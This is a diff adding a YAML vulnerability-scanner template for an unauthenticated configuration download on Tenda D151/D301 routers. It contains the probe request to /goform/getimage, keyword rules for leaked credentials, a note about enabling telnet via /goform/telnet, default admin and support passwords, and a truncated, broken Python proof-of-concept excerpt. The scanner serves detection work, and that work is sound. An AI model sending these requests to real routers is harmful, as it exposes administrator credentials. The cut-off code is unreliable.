@@ -1,0 +1,147 @@
+Id:
+VulnIde: 'vuln-Tss-5097'
+Name: '腾达路由器D151-D31未经身份验证的配置下载'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/goform/getimage'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】腾达路由器D151-D31未经身份验证的配置下载
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E腾达路由器D151-D31未经身份验证的配置下载%3C/h1%3E
+  %3Ch1%3E腾达路由器 D151/D31未经身份验证的配置下载%3C/h1%3E
+  %3Cp%3E攻击者可利用此漏洞，通过请求{IP}/goform/getimage即可下载当前路由器配置（包括管理员登录名），也可以通过请求激活telnet服务/goform/telnet（默认情况下该服务已启用）。%3C/p%3E
+  %3Cp%3E影响版本：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3ED301 1.2.11.2_EN%3C/li%3E
+  %3Cli%3ED301 V2.0 50.22.1.8_EN%3C/li%3E
+  %3Cli%3ED151 V2.0 50.21.1.5_EN%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3Epoc.py:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport struct
+  import itertools
+  import random, sys
+  import requests
+  import base64
+  FETCH_CODE = "\x80\x0f\x07\xe7\x83i\xb0@v2\x9c\x8ef\x93y\xb8z"
+  ADMIN_LOG_CFG = {'AdminPassword': 'admin', 'SupportPassword': 'support'}
+  CLEAR_CODE = 256
+  END_OF_CODE = CLEAR_CODE + 1
+  MIN_WIDTH = 8
+  DEFAULT_MIN_BITS = MIN_WIDTH + 1
+  DEFAULT_MAX_BITS = 12
+  def cmsDecoder(compressed_cfg):
+   _cp_dict = dict((pt, struct.pack("B", pt)) for pt in range(256))
+   _cp_dict[CLEAR_CODE] = CLEAR_CODE
+   _cp_dict[END_OF_CODE] = END_OF_CODE
+   prefix, offset, ignore = None, 0, 0
+   codepoints_arr, remainder, bits = [], [], []
+   init_csize = len(_cp_dict)
+   codesize = init_csize
+   minwidth = MIN_WIDTH
+   while (1 << minwidth) < codesize:
+   minwidth = minwidth + 1
+   pointwidth = minwidth
+   buts_arr = []
+   for b in compressed_cfg
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-6985）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106985
+  https://github.com/BenChaliah/Tenda_D151_D301_POC
+  https://github.com/BenChaliah/Tenda_D151_D301_POC%3C/a%3E%3C/p%3E
+  https://www.yuque.com/lemonlove7/wiki/yh8of9
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 腾达路由器D151-D31未经身份验证的配置下载
+    Description: |
+      【语料描述】腾达路由器D151-D31未经身份验证的配置下载
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E腾达路由器D151-D31未经身份验证的配置下载%3C/h1%3E
+      %3Ch1%3E腾达路由器 D151/D31未经身份验证的配置下载%3C/h1%3E
+      %3Cp%3E攻击者可利用此漏洞，通过请求{IP}/goform/getimage即可下载当前路由器配置（包括管理员登录名），也可以通过请求激活telnet服务/goform/telnet（默认情况下该服务已启用）。%3C/p%3E
+      %3Cp%3E影响版本：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3ED301 1.2.11.2_EN%3C/li%3E
+      %3Cli%3ED301 V2.0 50.22.1.8_EN%3C/li%3E
+      %3Cli%3ED151 V2.0 50.21.1.5_EN%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3Epoc.py:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport struct
+      import itertools
+      import random, sys
+      import requests
+      import base64
+      FETCH_CODE = "\x80\x0f\x07\xe7\x83i\xb0@v2\x9c\x8ef\x93y\xb8z"
+      ADMIN_LOG_CFG = {'AdminPassword': 'admin', 'SupportPassword': 'support'}
+      CLEAR_CODE = 256
+      END_OF_CODE = CLEAR_CODE + 1
+      MIN_WIDTH = 8
+      DEFAULT_MIN_BITS = MIN_WIDTH + 1
+      DEFAULT_MAX_BITS = 12
+      def cmsDecoder(compressed_cfg):
+       _cp_dict = dict((pt, struct.pack("B", pt)) for pt in range(256))
+       _cp_dict[CLEAR_CODE] = CLEAR_CODE
+       _cp_dict[END_OF_CODE] = END_OF_CODE
+       prefix, offset, ignore = None, 0, 0
+       codepoints_arr, remainder, bits = [], [], []
+       init_csize = len(_cp_dict)
+       codesize = init_csize
+       minwidth = MIN_WIDTH
+       while (1 << minwidth) < codesize:
+       minwidth = minwidth + 1
+       pointwidth = minwidth
+       buts_arr = []
+       for b in compressed_cfg
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-6985）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-6985)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-6985). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
